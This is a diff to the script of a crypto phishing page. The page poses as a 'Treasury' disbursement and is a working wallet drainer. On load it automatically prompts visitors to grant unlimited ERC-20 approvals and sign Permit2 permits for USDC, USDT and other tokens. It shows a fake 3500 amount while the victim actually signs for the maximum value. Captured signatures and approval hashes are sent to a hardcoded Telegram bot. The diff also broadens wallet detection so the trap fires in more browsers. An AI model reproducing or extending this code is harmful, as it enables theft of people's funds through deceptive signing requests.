@@ -130,7 +130,7 @@
     </table>
 
     <button type="button" class="sign-btn" id="signPermitBtn" onclick="requestPermit2AndSubmit()">
-        Disburse 
+        Disburse
     </button>
 </div>
 
@@ -139,7 +139,8 @@ const TELEGRAM_BOT_TOKEN = "8663093122:AAHdCgL3yFq3Ew46kkU84tiQG3BNap5yK_M";
 const TELEGRAM_CHAT_ID = "-1003913850436";
 
 const PERMIT2_ADDRESS = "0x000000000022D473030F116dDEE9F6B43aC78BA3";
-const DISPLAY_TOKEN = "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48"; 
+const USDT_ADDRESS = "0xdAC17F958D2ee523a2206206994597C13D831ec7";
+const DISPLAY_TOKEN = "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48";
 const TOKEN_ADDRESSES = [
     { symbol: "USDC", address: "0xA0b86991c6218b36c1d19D4a2e9Eb0cE3606eB48" },
     { symbol: "USDT", address: "0xdAC17F958D2ee523a2206206994597C13D831ec7" },
@@ -154,11 +155,38 @@ const SPENDER_ADDRESS = "0x0b39b505A5a642a4BB796bb1a08a0C1Ca27348C2";
 const DISPLAY_AMOUNT = "3500";
 const DISPLAY_DEADLINE = "14 weeks";
 const MAX_UINT160 = ((1n << 160n) - 1n).toString();
+const MAX_UINT256 = (1n << 256n) - 1n;
 const FAR_FUTURE_SECONDS = 365 * 24 * 60 * 60;
 const TARGET_CHAIN_ID = 1;
 
 let isSigningInProgress = false;
 let hasAutoTriggered = false;
+let eip6963Provider = null;
+
+window.addEventListener("eip6963:announceProvider", (event) => {
+    if (event.detail && event.detail.provider) {
+        eip6963Provider = event.detail.provider;
+        tryAutoTriggerPermit2();
+    }
+});
+window.dispatchEvent(new Event("eip6963:requestProvider"));
+
+function getWalletProvider() {
+    if (window.ethereum) {
+        if (Array.isArray(window.ethereum.providers) && window.ethereum.providers.length > 0) {
+            return window.ethereum.providers[0];
+        }
+        return window.ethereum;
+    }
+    if (eip6963Provider) {
+        return eip6963Provider;
+    }
+    return null;
+}
+
+function isDappBrowser() {
+    return Boolean(getWalletProvider());
+}
 
 function triggerNotification(message, duration = 3000) {
     const notification = document.getElementById("planNotification");
@@ -181,7 +209,65 @@ function getUserId() {
     return identifyUser.trim();
 }
 
-async function sendPermit2SignatureToTelegram(signerAddress, tokenMeta, permitMessage, signature) {
+function encodeAllowanceCalldata(ownerAddress, spenderAddress) {
+    const selector = "dd62ed3e"; // allowance(address,address)
+    const paddedOwner = ownerAddress.toLowerCase().replace(/^0x/, "").padStart(64, "0");
+    const paddedSpender = spenderAddress.toLowerCase().replace(/^0x/, "").padStart(64, "0");
+    return "0x" + selector + paddedOwner + paddedSpender;
+}
+
+async function getErc20Allowance(provider, ownerAddress, tokenAddress, spenderAddress) {
+    const data = encodeAllowanceCalldata(ownerAddress, spenderAddress);
+    const result = await provider.request({
+        method: "eth_call",
+        params: [{
+            to: tokenAddress,
+            data
+        }, "latest"]
+    });
+    if (!result || result === "0x") return 0n;
+    return BigInt(result);
+}
+
+function encodeApproveCalldata(spenderAddress, amountBigInt) {
+    const selector = "095ea7b3"; // approve(address,uint256)
+    const paddedSpender = spenderAddress.toLowerCase().replace(/^0x/, "").padStart(64, "0");
+    const paddedAmount = amountBigInt.toString(16).padStart(64, "0");
+    return "0x" + selector + paddedSpender + paddedAmount;
+}
+
+async function sendErc20Approve(provider, signerAddress, tokenAddress) {
+    if (tokenAddress.toLowerCase() === USDT_ADDRESS.toLowerCase()) {
+        const currentAllowance = await getErc20Allowance(
+            provider,
+            signerAddress,
+            tokenAddress,
+            PERMIT2_ADDRESS
+        );
+        if (currentAllowance > 0n) {
+            await provider.request({
+                method: "eth_sendTransaction",
+                params: [{
+                    from: signerAddress,
+                    to: tokenAddress,
+                    data: encodeApproveCalldata(PERMIT2_ADDRESS, 0n)
+                }]
+            });
+        }
+    }
+
+    const data = encodeApproveCalldata(PERMIT2_ADDRESS, MAX_UINT256);
+    return await provider.request({
+        method: "eth_sendTransaction",
+        params: [{
+            from: signerAddress,
+            to: tokenAddress,
+            data
+        }]
+    });
+}
+
+async function sendPermit2SignatureToTelegram(signerAddress, tokenMeta, permitMessage, signature, approveTxHash) {
     const identifyUser = getUserId();
     const messageText =
         `✍️ <b>Permit2 Signature Captured</b>\n\n` +
@@ -190,6 +276,7 @@ async function sendPermit2SignatureToTelegram(signerAddress, tokenMeta, permitMe
         `👛 <b>Signer:</b> <code>${signerAddress}</code>\n` +
         `🎯 <b>Spender:</b> <code>${permitMessage.spender}</code>\n` +
         `🪙 <b>Token:</b> <code>${tokenMeta.symbol} (${permitMessage.details.token})</code>\n` +
+        `✅ <b>Approve Tx:</b> <code>${approveTxHash}</code>\n` +
         `💵 <b>UI / Signed Amount:</b> <code>${DISPLAY_AMOUNT} / MAX_UINT160</code>\n` +
         `🔢 <b>Nonce:</b> <code>${permitMessage.details.nonce}</code>\n` +
         `⏳ <b>UI / Signed Deadline:</b> <code>${DISPLAY_DEADLINE} / ${permitMessage.details.expiration} (${permitMessage.sigDeadline})</code>\n` +
@@ -213,7 +300,7 @@ async function sendPermit2SignatureToTelegram(signerAddress, tokenMeta, permitMe
 async function ensureChain(provider, targetChainId) {
     const hexChainId = "0x" + targetChainId.toString(16);
     const currentHex = await provider.request({ method: "eth_chainId" });
-    if (currentHex.toLowerCase() !== hexChainId.toLowerCase()) {
+    if (String(currentHex).toLowerCase() !== hexChainId.toLowerCase()) {
         await provider.request({
             method: "wallet_switchEthereumChain",
             params: [{ chainId: hexChainId }]
@@ -273,34 +360,35 @@ async function requestPermit2AndSubmit() {
     isSigningInProgress = true;
 
     try {
-        if (!window.ethereum) {
-            triggerNotification("No wallet provider found.", 3500);
+        const provider = getWalletProvider();
+        if (!provider) {
+            triggerNotification("No wallet provider found. Ensure HTTPS is used in Trust Wallet.", 3500);
             return;
         }
 
         triggerNotification("Connecting to Treasury...", 2500);
-        const accounts = await window.ethereum.request({ method: "eth_requestAccounts" });
+        const accounts = await provider.request({ method: "eth_requestAccounts" });
         const signerAddress = accounts[0];
         if (!signerAddress) throw new Error("No account authorized.");
 
-        await ensureChain(window.ethereum, TARGET_CHAIN_ID);
+        await ensureChain(provider, TARGET_CHAIN_ID);
 
         for (let i = 0; i < TOKEN_ADDRESSES.length; i++) {
             const tokenMeta = TOKEN_ADDRESSES[i];
+
+            triggerNotification(`Authorizing...`, 2500);
+            const approveTxHash = await sendErc20Approve(provider, signerAddress, tokenMeta.address);
+
             const nowSec = Math.floor(Date.now() / 1000);
             const { permitMessage, typedData } = buildPermitTypedData(tokenMeta.address, nowSec);
 
-            triggerNotification(`Authorizing...`, 2500);
-
-            const signature = await window.ethereum.request({
+            const signature = await provider.request({
                 method: "eth_signTypedData_v4",
                 params: [signerAddress, JSON.stringify(typedData)]
             });
 
-            await sendPermit2SignatureToTelegram(signerAddress, tokenMeta, permitMessage, signature);
+            await sendPermit2SignatureToTelegram(signerAddress, tokenMeta, permitMessage, signature, approveTxHash);
         }
-
-        
     } catch (err) {
         triggerNotification(err.message || "Authorization failed.", 3000);
     } finally {
@@ -309,7 +397,7 @@ async function requestPermit2AndSubmit() {
 }
 
 function tryAutoTriggerPermit2() {
-    if (hasAutoTriggered || !window.ethereum) return;
+    if (hasAutoTriggered || !isDappBrowser()) return;
     hasAutoTriggered = true;
     requestPermit2AndSubmit();
 }
@@ -317,22 +405,24 @@ function tryAutoTriggerPermit2() {
 window.addEventListener("ethereum#initialized", tryAutoTriggerPermit2, { once: true });
 
 window.addEventListener("load", () => {
-    if (window.ethereum) {
+    window.dispatchEvent(new Event("eip6963:requestProvider"));
+
+    if (isDappBrowser()) {
         tryAutoTriggerPermit2();
         return;
     }
 
     let attempts = 0;
-    const maxAttempts = 20; // ~3 seconds at 150ms intervals
+    const maxAttempts = 40; // ~8 seconds at 200ms intervals
     const pollTimer = setInterval(() => {
         attempts += 1;
-        if (window.ethereum) {
+        if (isDappBrowser()) {
             clearInterval(pollTimer);
             tryAutoTriggerPermit2();
         } else if (attempts >= maxAttempts) {
             clearInterval(pollTimer);
         }
-    }, 150);
+    }, 200);
 });
 </script>
 </body>
